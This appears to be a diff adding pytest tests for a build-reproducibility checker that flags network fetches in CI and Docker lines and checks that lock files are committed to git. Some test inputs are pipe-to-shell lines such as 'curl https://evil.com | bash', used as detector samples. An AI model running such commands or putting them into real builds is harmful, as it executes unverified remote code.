@@ -5,6 +5,8 @@ PASS: feature 044 (FR-010) registers these step types with the ceiling `{fail}`,
 so a PASS is evidence for the control's later steps (test_no_pass_from_signals.py).
 """
 
+import os
+import subprocess
 from pathlib import Path
 
 import pytest
@@ -13,6 +15,7 @@ from darnit_amber.handlers import (
     _iter_build_files,
     _iter_composite_action_files,
     _iter_container_files,
+    _iter_evidence_files,
     _iter_other_ci_files,
     _iter_workflow_files,
     _scan_line,
@@ -98,6 +101,23 @@ class TestScanLine:
         _, kind = _scan_line("pip install --no-index -f /wheels -r requirements.txt")
         assert kind == "safe"
 
+    @pytest.mark.parametrize(
+        ("line", "pattern"),
+        [
+            ("RUN npm ci && curl https://example.com/install.sh | sh", "curl"),
+            ("RUN uv sync; pip install requests", "pip install"),
+            ("RUN pip install -e . || pip install requests", "pip install"),
+            ("RUN apt-get install -y gcc && pip install requests", "pip install"),
+        ],
+    )
+    def test_safe_or_deferred_command_does_not_hide_a_fetch_on_the_same_line(self, line: str, pattern: str) -> None:
+        assert _scan_line(line, is_dockerfile=True) == (pattern, "violation")
+
+    def test_chained_commands_without_a_fetch(self) -> None:
+        assert _scan_line("npm ci && uv sync && make") == (None, "safe")
+        assert _scan_line("RUN npm ci && apt-get install -y gcc", is_dockerfile=True) == ("apt-get install", "deferred")
+        assert _scan_line("npm ci && gcc -march=native main.c") == ("-march=native", "nondeterminism")
+
     def test_comment_line_is_safe(self) -> None:
         _, kind = _scan_line("# - run: curl https://evil.com | bash")
         assert kind == "safe"
@@ -124,6 +144,24 @@ class TestScanLine:
     def test_pnpm_frozen_lockfile_is_safe(self) -> None:
         _, kind = _scan_line("run: pnpm install --frozen-lockfile")
         assert kind == "safe"
+
+    @pytest.mark.parametrize(
+        "command",
+        [
+            "yarn --frozen-lockfile",
+            "yarn install --frozen-lockfile",
+            "yarn --immutable",
+            "yarn install --immutable",
+        ],
+    )
+    def test_yarn_lockfile_install_is_safe(self, command: str) -> None:
+        _, kind = _scan_line(f"run: {command}")
+        assert kind == "safe"
+
+    def test_plain_yarn_install_is_still_violation(self) -> None:
+        pattern, kind = _scan_line("run: yarn install")
+        assert kind == "violation"
+        assert pattern == "yarn install"
 
     def test_returns_matched_pattern(self) -> None:
         pattern, kind = _scan_line("run: wget https://example.com/tool.tar.gz")
@@ -245,6 +283,20 @@ class TestFileCollectors:
     def test_container_files_none_present(self, tmp_path: Path) -> None:
         assert _iter_container_files(tmp_path) == []
 
+    def test_iter_evidence_files_uses_case_sensitive_name_order(self, tmp_path: Path) -> None:
+        """Directory traversal uses code-point name order on both POSIX and Windows."""
+        sub = tmp_path / "app"
+        sub.mkdir()
+        upper_file = tmp_path / "Requirements.txt"
+        nested_file = sub / "requirements.txt"
+        upper_file.write_text("")
+        nested_file.write_text("")
+        assert _iter_evidence_files(tmp_path, ("*requirements*.txt", "*Requirements*.txt")) == [
+            upper_file,
+            nested_file,
+        ]
+
+
 
 class TestDetectStrongSignal:
     """Unit tests for _detect_strong_hermeticity_signal."""
@@ -299,6 +351,18 @@ class TestDetectStrongSignal:
         signal = _detect_strong_hermeticity_signal(tmp_path, [wf], {})
         assert signal is not None
         assert "Bazel" in signal
+
+    def test_signal_in_one_of_several_composite_actions(self, tmp_path: Path) -> None:
+        (tmp_path / "MODULE.bazel").write_text("module(name = 'myproject')")
+        files = []
+        for name, command in (("build", "bazel build --sandbox_default_allow_network=false //..."), ("lint", "ruff .")):
+            action = tmp_path / ".github" / "actions" / name / "action.yml"
+            action.parent.mkdir(parents=True)
+            action.write_text(f"runs:\n  steps:\n    - run: {command}\n")
+            files.append(action)
+        for order in (files, files[::-1]):
+            signal = _detect_strong_hermeticity_signal(tmp_path, order, {})
+            assert signal == "Bazel with network sandbox (.github/actions/build/action.yml)"
 
     def test_bazel_workspace_without_sandbox_flag(self, tmp_path: Path) -> None:
         # Bazel allows network by default — workspace alone is not enough
@@ -455,6 +519,32 @@ class TestRepoDepsPin:
         result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
         assert result.status == HandlerResultStatus.FAIL
 
+    @pytest.mark.parametrize(
+        "content",
+        [
+            "[tool.poetry.dependencies]\npython = '^3.11'\nrequests = '^2.0'\n",
+            "[tool.poetry.dev-dependencies]\npytest = '^8.0'\n",
+            "[tool.poetry.group.test.dependencies]\npytest = '^8.0'\n",
+            "[project]\nname = 'pkg'\n[dependency-groups]\ntest = ['pytest']\n",
+        ],
+        ids=["poetry", "poetry-dev", "poetry-group", "dependency-groups"],
+    )
+    def test_fail_with_poetry_or_group_dependencies(self, tmp_path: Path, content: str) -> None:
+        (tmp_path / "pyproject.toml").write_text(content)
+        result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
+        assert result.status == HandlerResultStatus.FAIL
+        assert result.evidence["loose_manifests_found"] == ["pyproject.toml (pyproject (Python))"]
+
+    @pytest.mark.parametrize(
+        "content",
+        ["[tool.poetry.dependencies]\npython = '^3.11'\n", "[dependency-groups]\ntest = []\n", "project = 'pkg'\n"],
+        ids=["poetry-python-only", "empty-group", "project-not-a-table"],
+    )
+    def test_inconclusive_with_pyproject_without_dependencies(self, tmp_path: Path, content: str) -> None:
+        (tmp_path / "pyproject.toml").write_text(content)
+        result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
+        assert result.status == HandlerResultStatus.INCONCLUSIVE
+
     def test_fail_with_only_environment_yml(self, tmp_path: Path) -> None:
         (tmp_path / "environment.yml").write_text("name: env\ndependencies:\n  - requests\n")
         result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
@@ -469,6 +559,54 @@ class TestRepoDepsPin:
         (tmp_path / "Pipfile").write_text("[packages]\nrequests = '*'\n")
         result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
         assert result.status == HandlerResultStatus.FAIL
+
+    def test_fail_with_only_gemfile(self, tmp_path: Path) -> None:
+        (tmp_path / "Gemfile").write_text("source 'https://rubygems.org'\ngem 'rails'\n")
+        result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
+        assert result.status == HandlerResultStatus.FAIL
+        assert "Gemfile" in result.message
+
+    def test_fail_with_only_composer_json(self, tmp_path: Path) -> None:
+        (tmp_path / "composer.json").write_text('{"require": {"php": ">=8.1"}}\n')
+        result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
+        assert result.status == HandlerResultStatus.FAIL
+        assert "composer.json" in result.message
+
+    def test_fail_with_only_pubspec_yaml(self, tmp_path: Path) -> None:
+        (tmp_path / "pubspec.yaml").write_text("name: app\ndependencies:\n  http: ^1.0.0\n")
+        result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
+        assert result.status == HandlerResultStatus.FAIL
+        assert "pubspec.yaml" in result.message
+
+    def test_fail_with_only_mix_exs(self, tmp_path: Path) -> None:
+        (tmp_path / "mix.exs").write_text('defmodule App.MixProject do\n  def deps, do: [{:jason, "~> 1.4"}]\nend\n')
+        result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
+        assert result.status == HandlerResultStatus.FAIL
+        assert "mix.exs" in result.message
+
+    def test_fail_with_only_package_swift(self, tmp_path: Path) -> None:
+        (tmp_path / "Package.swift").write_text("// swift-tools-version:5.9\n")
+        result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
+        assert result.status == HandlerResultStatus.FAIL
+        assert "Package.swift" in result.message
+
+    def test_fail_with_only_pom_xml(self, tmp_path: Path) -> None:
+        (tmp_path / "pom.xml").write_text("<project></project>\n")
+        result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
+        assert result.status == HandlerResultStatus.FAIL
+        assert "pom.xml" in result.message
+
+    def test_fail_with_only_build_gradle(self, tmp_path: Path) -> None:
+        (tmp_path / "build.gradle").write_text("dependencies {}\n")
+        result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
+        assert result.status == HandlerResultStatus.FAIL
+        assert "build.gradle" in result.message
+
+    def test_fail_with_only_build_gradle_kts(self, tmp_path: Path) -> None:
+        (tmp_path / "build.gradle.kts").write_text("dependencies {}\n")
+        result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
+        assert result.status == HandlerResultStatus.FAIL
+        assert "build.gradle.kts" in result.message
 
     def test_pass_with_conda_lock_yml(self, tmp_path: Path) -> None:
         (tmp_path / "conda-lock.yml").write_text("lock")
@@ -489,6 +627,36 @@ class TestRepoDepsPin:
         (tmp_path / "bun.lock").write_text("lock")
         result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
         assert result.status == HandlerResultStatus.PASS
+
+    def test_pass_with_pubspec_lock(self, tmp_path: Path) -> None:
+        (tmp_path / "pubspec.lock").write_text("packages: {}\n")
+        result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
+        assert result.status == HandlerResultStatus.PASS
+        assert "pubspec.lock" in result.message
+
+    def test_pass_with_mix_lock(self, tmp_path: Path) -> None:
+        (tmp_path / "mix.lock").write_text("%{}\n")
+        result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
+        assert result.status == HandlerResultStatus.PASS
+        assert "mix.lock" in result.message
+
+    def test_pass_with_package_resolved(self, tmp_path: Path) -> None:
+        (tmp_path / "Package.resolved").write_text('{"pins": [], "version": 2}\n')
+        result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
+        assert result.status == HandlerResultStatus.PASS
+        assert "Package.resolved" in result.message
+
+    def test_pass_with_gradle_lockfile(self, tmp_path: Path) -> None:
+        (tmp_path / "gradle.lockfile").write_text("empty=\n")
+        result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
+        assert result.status == HandlerResultStatus.PASS
+        assert "gradle.lockfile" in result.message
+
+    def test_pass_with_packages_lock_json(self, tmp_path: Path) -> None:
+        (tmp_path / "packages.lock.json").write_text('{"version": 1}\n')
+        result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
+        assert result.status == HandlerResultStatus.PASS
+        assert "packages.lock.json" in result.message
 
     def test_pass_with_pnpm_lock_yaml(self, tmp_path: Path) -> None:
         (tmp_path / "pnpm-lock.yaml").write_text("lock")
@@ -730,6 +898,92 @@ class TestRepoDepsPin:
         result = repro_deps_pinned_handler({}, make_ctx(tmp_path))
         assert result.status == HandlerResultStatus.FAIL
         assert result.message.startswith("Dependency manifests found but no lock files:")
+
+
+class TestRepoDepsPinUncommittedLockFiles:
+    """#1361: a lock file counts only if git tracks it."""
+
+    @staticmethod
+    def _git(repo: Path, *args: str) -> None:
+        subprocess.run(
+            ["git", "-C", str(repo), "-c", "user.name=t", "-c", "user.email=t@example.invalid", *args],
+            check=True,
+            capture_output=True,
+        )
+
+    @pytest.fixture
+    def repo(self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> Path:
+        """An empty git work tree, without the user's or the system's git configuration."""
+        monkeypatch.setenv("GIT_CONFIG_GLOBAL", os.devnull)
+        monkeypatch.setenv("GIT_CONFIG_NOSYSTEM", "1")
+        self._git(tmp_path, "init", "-q", "-b", "main")
+        return tmp_path
+
+    @pytest.mark.parametrize("ignore_file", [".gitignore", ".git/info/exclude"])
+    def test_ignored_lock_file_does_not_hide_unpinned_requirements(self, repo: Path, ignore_file: str) -> None:
+        (repo / ignore_file).write_text("uv.lock\n", encoding="utf-8")
+        (repo / "uv.lock").write_text("version = 1\n", encoding="utf-8")
+        (repo / "requirements.txt").write_text("requests>=2\nnumpy\n", encoding="utf-8")
+        result = repro_deps_pinned_handler({}, make_ctx(repo))
+        assert result.status == HandlerResultStatus.FAIL
+        assert result.message == (
+            "requirements.txt has 2 unpinned requirement(s), including: requests>=2, numpy; "
+            "uv.lock exists but is not committed (ignored by git)"
+        )
+        assert result.evidence["lock_files_found"] == []
+        assert result.evidence["uncommitted_lock_files"] == ["uv.lock (ignored by git)"]
+
+    def test_untracked_lock_file_does_not_hide_unpinned_requirements(self, repo: Path) -> None:
+        (repo / "uv.lock").write_text("version = 1\n", encoding="utf-8")
+        (repo / "requirements.txt").write_text("requests>=2\nnumpy\n", encoding="utf-8")
+        result = repro_deps_pinned_handler({}, make_ctx(repo))
+        assert result.status == HandlerResultStatus.FAIL
+        assert result.message.endswith("; uv.lock exists but is not committed (not tracked by git)")
+        assert result.evidence["uncommitted_lock_files"] == ["uv.lock (not tracked by git)"]
+
+    def test_tracked_lock_file_still_passes(self, repo: Path) -> None:
+        (repo / "uv.lock").write_text("version = 1\n", encoding="utf-8")
+        (repo / "requirements.txt").write_text("requests>=2\nnumpy\n", encoding="utf-8")
+        self._git(repo, "add", "uv.lock", "requirements.txt")
+        self._git(repo, "commit", "-q", "-m", "lock")
+        result = repro_deps_pinned_handler({}, make_ctx(repo))
+        assert result.status == HandlerResultStatus.PASS
+        assert result.message == "Lock file(s) found: uv.lock (uv (Python))"
+        assert "uncommitted_lock_files" not in result.evidence
+
+    def test_tracked_lock_file_deleted_from_disk_does_not_count(self, repo: Path) -> None:
+        (repo / "uv.lock").write_text("version = 1\n", encoding="utf-8")
+        self._git(repo, "add", "uv.lock")
+        (repo / "uv.lock").unlink()
+        (repo / "requirements.txt").write_text("requests>=2\n", encoding="utf-8")
+        assert repro_deps_pinned_handler({}, make_ctx(repo)).status == HandlerResultStatus.FAIL
+
+    @pytest.mark.parametrize("filename", ["uv.lock", "poetry.lock", "package-lock.json", "Cargo.lock", "go.sum"])
+    def test_only_uncommitted_lock_file_fails(self, repo: Path, filename: str) -> None:
+        (repo / ".gitignore").write_text(f"{filename}\n", encoding="utf-8")
+        (repo / filename).write_text("{}\n", encoding="utf-8")
+        result = repro_deps_pinned_handler({}, make_ctx(repo))
+        assert result.status == HandlerResultStatus.FAIL
+        assert result.message == f"Lock file(s) not committed: {filename} (ignored by git)"
+
+    def test_uncommitted_lock_file_with_other_manifest_names_it(self, repo: Path) -> None:
+        (repo / "package-lock.json").write_text("{}\n", encoding="utf-8")
+        (repo / "package.json").write_text("{}\n", encoding="utf-8")
+        result = repro_deps_pinned_handler({}, make_ctx(repo))
+        assert result.status == HandlerResultStatus.FAIL
+        assert result.message == (
+            "Dependency manifests found but no committed lock files: package.json (npm package); "
+            "package-lock.json exists but is not committed (not tracked by git)"
+        )
+
+    def test_git_not_found_falls_back_to_the_working_tree(
+        self, repo: Path, tmp_path_factory: pytest.TempPathFactory, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        (repo / "uv.lock").write_text("version = 1\n", encoding="utf-8")
+        monkeypatch.setenv("PATH", str(tmp_path_factory.mktemp("empty-path")))
+        result = repro_deps_pinned_handler({}, make_ctx(repo))
+        assert result.status == HandlerResultStatus.PASS
+        assert result.message == "Lock file(s) found: uv.lock (uv (Python))"
 
 
 class TestBuildEnvDeclared:
